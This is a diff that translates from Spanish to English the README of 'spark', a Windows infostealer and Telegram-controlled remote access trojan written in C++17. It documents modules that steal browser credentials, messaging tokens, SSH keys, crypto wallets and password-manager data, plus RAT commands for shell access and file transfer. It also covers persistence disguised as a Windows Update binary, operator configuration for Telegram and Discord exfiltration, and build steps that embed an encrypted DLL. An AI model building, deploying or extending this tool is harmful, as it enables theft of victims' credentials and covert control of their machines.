@@ -1,80 +1,80 @@
 # spark
 
-Agente Windows en C++17: robo de credenciales y datos + exfiltración + RAT residente controlado por Telegram, con exfiltración espejo opcional a Discord.
+Windows agent in C++17: credential/data stealing + exfiltration + Telegram-controlled resident RAT, with optional mirrored exfiltration to Discord.
 
-Dos formatos de despliegue con el mismo núcleo (`SPARK_COMMON`):
+Two deployment formats sharing the same core (`SPARK_COMMON`):
 
-- `spark.exe` — ejecutable autónomo.
-- `spark.dll` — `rundll32 spark.dll,Run` (residente) / `rundll32 spark.dll,StealOnce` (una sola pasada, sin persistencia ni residencia).
+- `spark.exe` — standalone executable.
+- `spark.dll` — `rundll32 spark.dll,Run` (resident) / `rundll32 spark.dll,StealOnce` (single pass, no persistence, no residency).
 
-## Módulos
+## Modules
 
-| Área | Módulo(s) |
+| Area | Module(s) |
 |---|---|
-| Navegadores Chromium (cookies, logins, historial; AppBound v20 + Edge elevator) | `browser`, `appbound`, `inject`, `fhandle`, `abdec` |
-| Navegadores Gecko (Firefox / Zen / Floorp / WaterFox / LibreWolf vía NSS) | `gecko` |
-| Telegram / Discord (sesiones, tokens) | `tgsteal`, `dtoken`, `telegram`, `discord` |
-| SSH, wallets cripto, Exodus, gaming | `ssh`, `crypto`, `exodus`, `gaming` |
-| WiFi, VPN, mail, gestores de contraseñas, TOTP, corp | `wifi`, `vpn`, `mail`, `passman`, `totp`, `corp` |
-| Archivos (Desktop / Documents / Downloads / USB) | `files` |
+| Chromium browsers (cookies, logins, history; AppBound v20 + Edge elevator) | `browser`, `appbound`, `inject`, `fhandle`, `abdec` |
+| Gecko browsers (Firefox / Zen / Floorp / WaterFox / LibreWolf via NSS) | `gecko` |
+| Telegram / Discord (sessions, tokens) | `tgsteal`, `dtoken`, `telegram`, `discord` |
+| SSH, crypto wallets, Exodus, gaming | `ssh`, `crypto`, `exodus`, `gaming` |
+| WiFi, VPN, mail, password managers, TOTP, corp | `wifi`, `vpn`, `mail`, `passman`, `totp`, `corp` |
+| Files (Desktop / Documents / Downloads / USB) | `files` |
 | Clipboard, screenshot, sysinfo, geo | `clipboard`, `screenshot`, `sysinfo`, `geo` |
-| Empaquetado y exfiltración (zip único) | `package`, `report` |
-| RAT residente + persistencia | `rat`, `stealpass` |
+| Packaging and exfiltration (single zip) | `package`, `report` |
+| Resident RAT + persistence | `rat`, `stealpass` |
 
-Red (`net/`): `http` (WinHTTP), `multipart`. Utilidades (`utils/`): `str`, `url`, `crypto`. SQLite/JSON mínimos propios: `minidb`, `minijson`.
+Networking (`net/`): `http` (WinHTTP), `multipart`. Utilities (`utils/`): `str`, `url`, `crypto`. Minimal in-house SQLite/JSON: `minidb`, `minijson`.
 
 ## RAT (Telegram)
 
-Al arrancar hace una pasada de robo+exfiltración y entra en loop `getUpdates`. Si ya hay un residente vivo, hace solo la pasada única y sale. Direccionamiento por objetivo: `user`, `host`, `user@host` (case-insensitive) o `all` para broadcast.
+On startup it runs one steal+exfiltrate pass and enters the `getUpdates` loop. If a resident instance is already alive, it only does the single pass and exits. Target addressing: `user`, `host`, `user@host` (case-insensitive), or `all` for broadcast.
 
-Comandos (`/help` los lista en el bot):
+Commands (`/help` lists them in the bot):
 
 ```text
 /help
-/shell <t> <comando>            shell con cwd pegajoso (salida OEM→UTF-8)
-/execute <t> [args] +exe adjunto
-/steal <t>                      pasada de robo+exfil bajo demanda
+/shell <t> <command>            shell with sticky cwd (OEM to UTF-8 output)
+/execute <t> [args] +attached exe
+/steal <t>                      on-demand steal+exfil pass
 /download <t> <remote_path>
-/upload <t> [dest] +fichero adjunto
+/upload <t> [dest] +attached file
 /shot <t>                       screenshot
 /ps <t> | /kill <t> <pid>
 /persist <t> [fix]
-/update <t> +exe adjunto        reemplaza el binario y relanza
+/update <t> +attached exe       replaces the binary and relaunches
 /uninstall <t>
 ```
 
-Persistencia (best effort): copia en `%APPDATA%\Microsoft\Windows\Update\` (`wuauclt.exe` / `wuaueng.dll` en modo DLL) + clave `Run` en HKCU (la DLL vía `rundll32`). Instancia única por mutex.
+Persistence (best effort): copy under `%APPDATA%\Microsoft\Windows\Update\` (`wuauclt.exe` / `wuaueng.dll` in DLL mode) + `Run` key in HKCU (the DLL via `rundll32`). Single instance via mutex.
 
-## Configuración
+## Configuration
 
 `src/config.h`:
 
 ```cpp
-inline const std::string TG_TOKEN = "...";   // token del bot
-inline const std::string TG_CHAT = "...";    // chat id operador
-inline const std::string DC_WEBHOOK = "..."; // webhook espejo
-inline const bool EXFIL_DC = true;           // false = solo Telegram
+inline const std::string TG_TOKEN = "...";   // bot token
+inline const std::string TG_CHAT = "...";    // operator chat id
+inline const std::string DC_WEBHOOK = "..."; // mirror webhook
+inline const bool EXFIL_DC = true;           // false = Telegram only
 ```
 
-## Compilación
+## Build
 
-Requiere Windows con MSVC 2022 (`cl`, solo para `abdec.dll`) y MinGW (`g++`). Salida en `build/` (ignorado por git, igual que `*.exe`/`*.dll`).
+Requires Windows with MSVC 2022 (`cl`, only for `abdec.dll`) and MinGW (`g++`). Output goes to `build/` (git-ignored, like `*.exe`/`*.dll`).
 
 ```powershell
 .\build.ps1
 ```
 
-Pasos: compila `abdec.dll` → la cifra a `build/abdec_blob.cpp` (`tools/enc_abdec.ps1`, array `kAbdec` embebido) → compila `build/spark.exe` y `build/spark.dll` estáticos (`-static-libstdc++ -static-libgcc -s`).
+Steps: builds `abdec.dll` → encrypts it into `build/abdec_blob.cpp` (`tools/enc_abdec.ps1`, embedded `kAbdec` array) → builds static `build/spark.exe` and `build/spark.dll` (`-static-libstdc++ -static-libgcc -s`).
 
-Vía CMake (misma salida):
+Via CMake (same output):
 
 ```powershell
 cmake -B build -G "MinGW Makefiles" ; cmake --build build
 ```
 
-`tools/` incluye además `tgtest.cpp` / `tgtest_google.cpp` (pruebas de exfiltración a Telegram).
+`tools/` also includes `tgtest.cpp` / `tgtest_google.cpp` (Telegram exfiltration tests).
 
-## Uso
+## Usage
 
 ```cmd
 spark.exe
